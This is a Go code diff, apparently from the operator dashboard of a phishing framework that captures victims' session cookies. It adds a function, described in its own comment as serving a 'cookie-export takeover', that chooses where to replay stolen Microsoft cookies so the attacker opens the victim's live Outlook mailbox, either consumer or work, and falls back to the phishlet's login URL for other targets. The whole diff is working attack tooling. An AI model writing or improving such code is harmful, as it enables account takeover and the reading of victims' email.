@@ -689,6 +689,31 @@ func exportCookieAttrs(domain string, tok *database.CookieToken) (string, bool, 
 	return cd, hostOnly, secure, path
 }
 
+// cookieExportTargetURL is where a cookie-export takeover should land. Opening
+// Microsoft's login host after injecting the jar just shows a sign-in page;
+// consumer Outlook cookies open the live mailbox directly, while work accounts
+// belong on Outlook on the web.
+func cookieExportTargetURL(phishlet string, pl *Phishlet, domains map[string]map[string]*database.CookieToken) string {
+	if strings.EqualFold(phishlet, "Msoft") {
+		for d := range domains {
+			dl := strings.ToLower(strings.TrimPrefix(d, "."))
+			if dl == "live.com" || strings.HasSuffix(dl, ".live.com") {
+				return "https://outlook.live.com/mail/0/"
+			}
+		}
+		return "https://outlook.office.com/mail/"
+	}
+	if pl != nil {
+		if u := pl.GetLoginUrl(); u != "" {
+			return u
+		}
+	}
+	for domain := range domains {
+		return "https://" + strings.TrimPrefix(domain, ".")
+	}
+	return ""
+}
+
 func (ds *DashboardServer) handleSessionCookies(w http.ResponseWriter, r *http.Request) {
 	id, err := strconv.Atoi(r.PathValue("id"))
 	if err != nil {
@@ -740,13 +765,9 @@ func (ds *DashboardServer) handleSessionCookies(w http.ResponseWriter, r *http.R
 
 	targetURL := ""
 	if pl, err := ds.cfg.GetPhishlet(s.Phishlet); err == nil {
-		targetURL = pl.GetLoginUrl()
-	}
-	if targetURL == "" {
-		for domain := range s.CookieTokens {
-			targetURL = "https://" + strings.TrimPrefix(domain, ".")
-			break
-		}
+		targetURL = cookieExportTargetURL(s.Phishlet, pl, s.CookieTokens)
+	} else {
+		targetURL = cookieExportTargetURL(s.Phishlet, nil, s.CookieTokens)
 	}
 
 	headerParts := make([]string, 0, len(cookies))
